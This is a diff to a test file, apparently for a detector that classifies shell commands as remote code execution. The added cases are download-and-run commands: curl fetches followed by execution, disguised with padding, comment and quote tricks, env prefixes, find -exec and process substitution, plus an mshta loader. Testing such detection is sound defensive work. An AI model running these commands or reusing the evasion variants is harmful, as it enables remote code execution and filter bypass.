@@ -456,11 +456,24 @@ _PAD = "a" * 600
         ("curl -o a [inert] ; env >f >" + "g" * 300 + " ./a", "remote_execution"),
         ('curl -o a [inert] ; >f X="' + "b " * 150 + '" bash a', "remote_execution"),
         ('curl -o a [inert] ; >"$(echo "a b")" bash a', "remote_execution"),
-        # A quote inside a comment does not open a string.
+        # A # outside a word, as a comment or not, makes the quote state unknown.
         (
             'curl -o a [inert] ; # it"s\necho "x\n"http://x.example/t?q=1&A=1" ./a',
             "remote_execution",
         ),
+        (
+            'curl -o a [inert] ; echo a\\ # "\n"http://x.example/t?q=1&A=1" ./a',
+            "remote_execution",
+        ),
+        (
+            'curl -o a [inert] ;# it"s\necho "x\n"http://x.example/t?q=1&A=1" ./a',
+            "remote_execution",
+        ),
+        # Prefixes after find -exec and process substitution, and a redirect
+        # after a wrapper option.
+        ('curl -o a [inert] ; find . -exec env X="' + "b " * 150 + '" ./a', "remote_execution"),
+        ('curl -o a [inert] ; cat <(X="' + "b " * 150 + '" ./a)', "remote_execution"),
+        ("curl -o a [inert] ; env -i >" + "f" * 300 + " ./a", "remote_execution"),
         ("curl -o a \uff02http://x.example/?q=1&./a\uff02", "remote_execution"),
         # Loaders with an .exe suffix or many options before the URL.
         ("mshta.exe http://x.example/a.hta", "remote_execution"),
